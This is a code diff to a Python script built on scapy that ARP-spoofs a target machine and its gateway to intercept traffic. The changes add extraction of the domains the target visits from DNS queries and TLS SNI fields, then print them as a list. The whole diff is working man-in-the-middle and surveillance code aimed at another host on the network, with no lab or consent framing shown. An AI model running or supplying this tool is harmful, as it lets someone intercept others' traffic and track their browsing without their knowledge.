@@ -1,7 +1,8 @@
 import sys
 import time
+import re
 import threading
-from scapy.all import ARP, Ether, srp, sendp, conf, sniff, IP
+from scapy.all import ARP, Ether, srp, sendp, conf, sniff, IP, DNS, DNSQR, TCP, Raw
 
 conf.verb = 0
 
@@ -30,6 +31,21 @@ def restore(target_ip, target_mac, source_ip, source_mac):
     packet = ether / arp
     sendp(packet, count=4, verbose=False)
 
+def extract_sni(pkt):
+    """Pulls a plausible domain name out of a TLS ClientHello's SNI field.
+    This is a simplified heuristic parser, not a full TLS parser."""
+    try:
+        raw_bytes = bytes(pkt[Raw].load)
+        if raw_bytes[0] != 0x16:  # TLS handshake record type
+            return None
+        text = raw_bytes.decode("latin-1", errors="ignore")
+        match = re.search(r"[a-zA-Z0-9][a-zA-Z0-9\-\.]{3,255}\.[a-zA-Z]{2,24}", text)
+        if match:
+            return match.group(0)
+    except Exception:
+        return None
+    return None
+
 def run_spoof(target_ip, gateway_ip, duration_seconds=30):
     print(f"Resolving MAC addresses for {target_ip} and {gateway_ip}...")
     target_mac = get_mac(target_ip)
@@ -44,10 +60,24 @@ def run_spoof(target_ip, gateway_ip, duration_seconds=30):
     print(f"Starting ARP spoof for {duration_seconds} seconds. Press Ctrl+C to stop early.")
 
     captured_packets = []
+    domains_seen = []
 
     def capture_handler(pkt):
-        if IP in pkt and (pkt[IP].src == target_ip or pkt[IP].dst == target_ip):
-            captured_packets.append(pkt)
+        if IP not in pkt or (pkt[IP].src != target_ip and pkt[IP].dst != target_ip):
+            return
+        captured_packets.append(pkt)
+
+        if DNS in pkt and pkt[DNS].qr == 0 and DNSQR in pkt:
+            try:
+                domain = pkt[DNSQR].qname.decode(errors="ignore").rstrip(".")
+                domains_seen.append({"domain": domain, "source": "DNS query"})
+            except Exception:
+                pass
+
+        elif TCP in pkt and Raw in pkt and pkt[TCP].dport == 443:
+            sni = extract_sni(pkt)
+            if sni:
+                domains_seen.append({"domain": sni, "source": "TLS SNI"})
 
     def run_sniffer():
         sniff(filter=f"host {target_ip}", prn=capture_handler, store=False, timeout=duration_seconds)
@@ -66,6 +96,14 @@ def run_spoof(target_ip, gateway_ip, duration_seconds=30):
         print(f"Sent {packet_count} spoof packets over {duration_seconds} seconds.")
         sniffer_thread.join()
         print(f"Captured {len(captured_packets)} packet(s) involving {target_ip}")
+
+        unique_domains = {}
+        for d in domains_seen:
+            unique_domains[d["domain"]] = d["source"]
+
+        print(f"\nFound {len(unique_domains)} unique domain(s):")
+        for domain, source in sorted(unique_domains.items()):
+            print(f"  {domain:<40} ({source})")
     except KeyboardInterrupt:
         print("\nStopped early by user.")
     finally:
